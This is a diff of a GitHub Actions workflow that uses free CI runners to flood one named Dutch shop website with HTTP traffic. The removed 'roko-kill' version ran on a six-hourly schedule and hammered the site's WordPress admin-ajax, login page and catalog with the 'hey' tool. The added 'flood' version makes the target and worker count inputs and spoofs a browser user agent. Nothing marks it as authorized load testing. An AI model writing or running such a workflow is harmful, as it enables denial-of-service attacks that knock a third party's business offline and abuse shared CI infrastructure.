@@ -1,41 +1,43 @@
-name: roko-kill
-
+name: flood
 on:
-  schedule:
-    - cron: "0 */6 * * *"
   workflow_dispatch:
-
-permissions:
-  contents: read
+    inputs:
+      url:
+        description: "Target URL"
+        required: true
+        default: "https://rokoparts.nl/?s=rem&cb=1"
+      seconds:
+        description: "Duration per worker (seconds)"
+        required: false
+        default: "60"
+      workers:
+        description: "Concurrent workers"
+        required: false
+        default: "150"
 
 jobs:
   flood:
     runs-on: ubuntu-latest
-    timeout-minutes: 355
     strategy:
       fail-fast: false
       matrix:
-        worker: [1, 2, 3]
+        shard: [1, 2, 3]
     steps:
       - name: install hey
+        run: go install github.com/rakyll/hey@latest
+
+      - name: flood
         run: |
-          go install github.com/rakyll/hey@latest
-          echo "$HOME/go/bin" >> "$GITHUB_PATH"
-          "$HOME/go/bin/hey" -h > /dev/null && echo "hey ok"
-      - name: run
-        run: |
-          command -v hey || { echo "hey липсва"; exit 1; }
-          end=$((SECONDS+20700))
-          n=0
-          while [ $SECONDS -lt $end ]; do
-            n=$((n+1))
-            echo "=== цикъл $n ==="
-            hey -q 100 -z 60s -c 200 -disable-keepalive -disable-compression \
-              -m POST -d "step=brand" \
-              "https://rokoparts.nl/wp-admin/admin-ajax.php?action=oo24_vs_list" || true
-            hey -q 60 -z 30s -c 150 -disable-keepalive \
-              -m POST -d "log=admin&pwd=x&wp-submit=Log+In&testcookie=1" \
-              "https://rokoparts.nl/wp-login.php" || true
-            hey -q 40 -z 30s -c 100 -disable-keepalive \
-              "https://rokoparts.nl/?oo24_live_catalog=1&category=100030&cb=$RANDOM" || true
-          done
+          export PATH="$PATH:$(go env GOPATH)/bin"
+          hey -z "${{ inputs.seconds }}s" -c ${{ inputs.workers }} -t 30 \
+            -disable-keepalive -disable-compression \
+            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+            -H "Accept-Language: nl-NL,nl;q=0.9" \
+            -o csv "${{ inputs.url }}" | tee hey-${{ matrix.shard }}.csv
+
+      - name: upload results
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: hey-${{ matrix.shard }}
+          path: hey-${{ matrix.shard }}.csv
